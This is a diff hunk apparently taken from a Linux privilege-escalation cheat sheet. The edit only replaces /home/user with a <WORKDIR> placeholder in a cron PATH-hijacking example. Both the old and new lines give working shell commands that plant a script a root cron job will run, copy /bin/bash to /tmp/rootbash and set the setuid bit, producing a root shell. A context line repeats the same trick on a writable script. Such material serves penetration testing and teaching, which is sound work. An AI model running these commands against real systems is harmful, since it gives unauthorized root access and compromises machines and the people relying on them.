@@ -168,10 +168,10 @@ echo 'cp /bin/bash /tmp/bash && chmod +s /tmp/bash' >> /writable/script.sh
 ```bash
 # If crontab has: PATH=/home/user:/usr/local/bin:/usr/bin
 # And runs: * * * * * root backup.sh (without full path)
-# Create /home/user/backup.sh:
-echo '#!/bin/bash' > /home/user/backup.sh
-echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /home/user/backup.sh
-chmod +x /home/user/backup.sh
+# Create <WORKDIR>/backup.sh:
+echo '#!/bin/bash' > <WORKDIR>/backup.sh
+echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> <WORKDIR>/backup.sh
+chmod +x <WORKDIR>/backup.sh
 ```
 
 ### Wildcard Injection (tar)
